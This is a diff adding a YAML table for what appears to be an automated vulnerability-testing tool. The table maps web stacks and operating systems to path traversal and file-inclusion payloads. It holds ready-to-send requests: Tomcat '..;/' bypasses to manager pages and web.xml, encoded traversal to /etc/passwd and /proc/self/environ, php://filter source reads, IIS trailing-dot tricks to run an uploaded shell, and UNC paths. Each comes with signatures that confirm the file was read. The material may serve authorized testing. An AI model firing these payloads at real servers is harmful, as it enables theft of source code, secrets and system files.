@@ -1,0 +1,142 @@
+# Per-server path normalization, and which encoding each one needs (recipe path_traversal_lfi_rfi, stages `fingerprint` and `os_stack_probe`).
+#
+# Two stages read this table: the first pass classifies what the edge does to a
+# path, and the second pass is re-entered when the first found normalization
+# rather than file content. So every row carries BOTH a stack selector and an OS
+# selector: the same ".." bytes that reach a file on Windows are inert on Linux,
+# and a merge_slashes answer on nginx says nothing about what Tomcat does.
+#
+# Checked 2026-11-27.
+table: fingerprints/traversal_stacks
+class: path_traversal_lfi_rfi
+kind: fingerprint
+checked: "2026-11-27"
+note: >-
+  The stack decides the payload, not the other way round: nginx collapses //
+  before location matching, Tomcat strips ;matrix params per segment, Spring's
+  PathPattern leaves %2f encoded, PHP leaves php://filter unrestricted by
+  allow_url_fopen, and any Windows stack strips a trailing dot or space. Sending
+  the generic ../ ladder first burns requests on forms that stack already
+  normalized, and reading a 200 as success is the class's false positive.
+source: "http://nginx.org/en/docs/http/ngx_http_core_module.html (merge_slashes); https://httpd.apache.org/docs/2.4/mod/mime.html; https://www.php.net/manual/en/wrappers.php.php; https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file; https://gitlab.gnome.org/GNOME/libxml2; docs/research/exposure.md s2.1-2.2"
+rows:
+  - id: nginx-merge-slashes-on
+    when: "stack == nginx and merge_slashes != off"
+    do: "GET /i/../<sibling-dir>/secret.txt and GET /i//../<sibling-dir>/secret.txt with --path-as-is"
+    oracle: "the body is the sibling directory's file (content), and the // form reaches the same handler as the single-slash form"
+    control: "GET /i/./<in-root-file> returns that file's bytes, proving the alias maps into a directory at all"
+    proves: "merge_slashes is on by default and the collapse happens before location matching; the alias directive is what leaves the root"
+    source: "http://nginx.org/en/docs/http/ngx_http_core_module.html (merge_slashes default on)"
+    checked: "2026-11-27"
+  - id: nginx-merge-slashes-off
+    when: "stack == nginx and merge_slashes == off"
+    do: "GET /i//<file> and GET //i/<file> where an exact-match location /i/ exists"
+    oracle: "the // path reaches a different handler than /i/<file> and returns a body the location block was meant to exclude"
+    control: "GET /i/<file> returns the intended body, proving both paths are served and the difference is the double slash"
+    proves: "with merge_slashes off the // is preserved into location matching, so an exact-match ACL can be stepped around"
+    source: "http://nginx.org/en/docs/http/ngx_http_core_module.html (merge_slashes)"
+    checked: "2026-11-27"
+  - id: tomcat-semicolon-matrix
+    when: "stack == tomcat or stack == spring_boot_tomcat"
+    do: "GET /app/..;/..;/manager/html and GET /app/%2e%2e;/WEB-INF/web.xml"
+    oracle: "the protected resource's body appears (manager HTML, or <web-app from web.xml), i.e. the container stripped ;params after the proxy normalized"
+    control: "the same path without ; returns the proxy's 400 or a 404, proving the semicolon segment is what reached the protected path"
+    proves: "matrix parameters are stripped per segment by the container and not by the proxy. Version claim UNVERIFIED - no Tomcat doc read; the signature is <web-app or Manifest-Version:"
+    source: "docs/research/exposure.md s2.1 (Tomcat row, version claim marked UNVERIFIED)"
+    checked: "2026-11-27"
+  - id: spring-pathpattern-encoded-slash
+    when: "stack == spring and endpoint_style == PathVariable"
+    do: "GET /files/..%2f..%2fetc%2fpasswd and compare with GET /files/%2e%2e%2f%2e%2e%2fetc%2fpasswd"
+    oracle: "the body contains root:x:0:0 while the plain-slash form is rejected, proving PathPattern passed the still-encoded %2f into the handler"
+    control: "GET /files/<known-in-root-name> returns that file, proving the handler resolves names at all"
+    proves: "PathPattern does not decode %2f before matching, so the segment reaches Paths.get intact. UNVERIFIED - no Spring Framework doc read this run"
+    source: "docs/research/exposure.md s2.1 (Spring row, marked UNVERIFIED)"
+    checked: "2026-11-27"
+  - id: express-decode-once
+    when: "stack == express or stack == node"
+    do: "GET /download?f=%2e%2e%2f%2e%2e%2fetc%2fpasswd and GET /download?f=..%252f..%252fetc%252fpasswd"
+    oracle: "the single-encoded form returns root:x:0:0 because decodeURIComponent ran once and path.join normalized; the double-encoded form returns a 404 or the literal name"
+    control: "GET /download?f=<in-root-name> returns that file's bytes, proving the parameter is a filename"
+    proves: "Node path.join('/srv','/etc/passwd') = '/srv/etc/passwd' while Python os.path.join discards to '/etc/passwd' - the two runtimes disagree, which is why absolute-path rows must be tried separately"
+    source: "docs/research/exposure.md s0.1 (measured join differential, E3)"
+    checked: "2026-11-27"
+  - id: php-filter-wrapper
+    when: "stack == php"
+    do: "GET /index.php?page=php://filter/convert.base64-encode/resource=index.php"
+    oracle: "the body is base64 that decodes to <?php, proving the wrapper read a source file and allow_url_fopen did not gate it"
+    control: "resource=index.php without the filter returns the rendered page, proving the wrapper path and the normal path are distinguishable"
+    proves: "php://filter is NOT restricted by allow_url_fopen or allow_url_include; only php://input, stdin, memory, temp are"
+    source: "https://www.php.net/manual/en/wrappers.php.php (wrapper options table)"
+    checked: "2026-11-27"
+  - id: apache-multi-extension
+    when: "stack == apache_httpd and handler_map == AddHandler"
+    do: "GET /uploads/x.gif.html and GET /uploads/x.html.gif where the upload dir allows both"
+    oracle: "x.gif.html is served as text/html (or executed if a PHP handler matches the final extension), i.e. a handler wins over the media type"
+    control: "GET /uploads/x.gif returns image/gif with no HTML rendering, proving the same directory serves a plain image inertly"
+    proves: "mod_mime resolves multiple extensions right-to-left for handlers and left-to-right for types; an upload filter that checks the first extension is bypassed"
+    source: "https://httpd.apache.org/docs/2.4/mod/mime.html (files with multiple extensions)"
+    checked: "2026-11-27"
+  - id: iis-windows-trailing-dot
+    when: "os == windows and (stack == iis or stack == aspnet)"
+    do: "GET /uploads/shell.aspx. and GET /uploads/shell.aspx%20 and GET /uploads/shell.asp:.jpg"
+    oracle: "the request resolves to shell.aspx and executes; the trailing dot or space is stripped by Win32 path parsing"
+    control: "GET /uploads/shell.aspx executes too, proving the handler is live before blaming the suffix trick"
+    proves: "Windows strips trailing dots/spaces and treats : as an ADS separator, so an extension denylist keyed on the exact name fails"
+    source: "https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file"
+    checked: "2026-11-27"
+  - id: windows-backslash
+    when: "os == windows"
+    do: "GET /download?file=..\\..\\..\\windows\\win.ini and ..%5c..%5cwindows%5cwin.ini"
+    oracle: "the body contains [extensions] or [fonts], proving win.ini was read"
+    control: "GET /download?file=.\\in-root.txt returns an in-root file, proving relative resolution happens in this handler"
+    proves: "on Windows \\ is a separator at the filesystem API, so a filter that only rejects ../ misses it"
+    source: "https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file"
+    checked: "2026-11-27"
+  - id: absolute-path-no-dots
+    when: "any"
+    do: "GET /download?file=/etc/passwd and GET /template?name=C:\\windows\\win.ini"
+    oracle: "the file content appears with no dot segment in the request at all"
+    control: "GET /download?file=<in-root-name> returns that file, proving the parameter is joined to a base"
+    proves: "an absolute path discards the base in Python's os.path.join and in most PHP/Java joins; this needs no traversal and is skipped by every ../-only payload set"
+    source: "docs/research/exposure.md s0.1 (os.path.join('/srv/app/files','/etc/passwd') = '/etc/passwd', E3)"
+    checked: "2026-11-27"
+  - id: os-linux-signature
+    when: "os == linux"
+    do: "GET /download?file=../../../../etc/passwd and ../../../../proc/self/environ"
+    oracle: "root:x:0:0 for passwd; PATH= or a secret-shaped line for environ"
+    control: "GET /download?file=../../../../etc/hostname returns the hostname, proving the traversal depth is not the problem"
+    proves: "the OS selector: on Linux the signature is /etc/passwd and /proc, not win.ini"
+    source: "https://www.kernel.org/doc/man-pages/ (proc(5)); CWE-22"
+    checked: "2026-11-27"
+  - id: double-decode-tier-split
+    when: "tier_count >= 2"
+    do: "GET %252e%252e%252f%252e%252e%252fetc%252fpasswd through the CDN, then the identical bytes directly to the origin"
+    oracle: "the CDN path returns the file while direct-to-origin returns 404 (or the reverse), proving one tier decodes twice"
+    control: "the single-encoded twin returns the same status on both tiers, proving the tiers agree on ordinary encoding"
+    proves: "which tier performs the second decode - the finding is the disagreement, not the payload"
+    source: "RFC 3986 s2.1; docs/research/exposure.md s2.2 T3"
+    checked: "2026-11-27"
+  - id: overlong-and-null-cheap-negative
+    when: "any"
+    do: "GET ..%c0%af..%c0%afetc%c0%afpasswd once, and ../../../etc/passwd%00.png once"
+    oracle: "no file content; the runtime answers 400 or raises a null-byte error, and the response is recorded as the kill observation"
+    control: "the plain ../ form on the same handler returns the file, proving the handler traverses and the encodings are simply rejected"
+    proves: "cheap negative probes: modern strict decoders reject overlong UTF-8 and NUL in paths (PHP >= 5.3.4). One request each, then move on"
+    source: "https://www.php.net/manual/en/wrappers.php.php; docs/research/exposure.md s7 (dead techniques)"
+    checked: "2026-11-27"
+  - id: os-windows-unc-and-drive
+    when: "os == windows and stack == iis"
+    do: "GET /download?file=\\\\127.0.0.1\\c$\\windows\\win.ini and GET /download?file=C:/windows/win.ini"
+    oracle: "win.ini content, or a UNC fetch that produces an OAST hit at 127.0.0.1-equivalent listener"
+    control: "GET /download?file=C:/windows/nope.ini returns 404, proving this handler reads drive-letter paths"
+    proves: "UNC paths turn traversal into an SMB fetch; on IIS this is the row that reaches a remote share rather than a local file"
+    source: "https://learn.microsoft.com/en-us/windows/win32/fileio/naming-a-file (UNC and drive-relative paths)"
+    checked: "2026-11-27"
+  - id: content-not-200-gate
+    when: "any"
+    do: "re-read the response body and match a fixed signature: root:[x*!]:0:0: for passwd, [extensions] for win.ini, <web-app for web.xml, Manifest-Version: for a JAR manifest, base64 decoding to <?php for source"
+    oracle: "the signature matches and the artifact is recorded; a 200 that echoes the requested path, shows a dashboard, or is empty matches nothing"
+    control: "the same handler reading a known in-root file returns that file's expected bytes, proving the matcher fires on real content"
+    proves: "the class gate: file content is the finding, status 200 never is. Applies to every row above"
+    source: "docs/research/exposure.md s2.2 (oracle rule); metis/tools/validators/tools.py _GROUND_TRUTH_SIGNATURES"
+    checked: "2026-11-27"
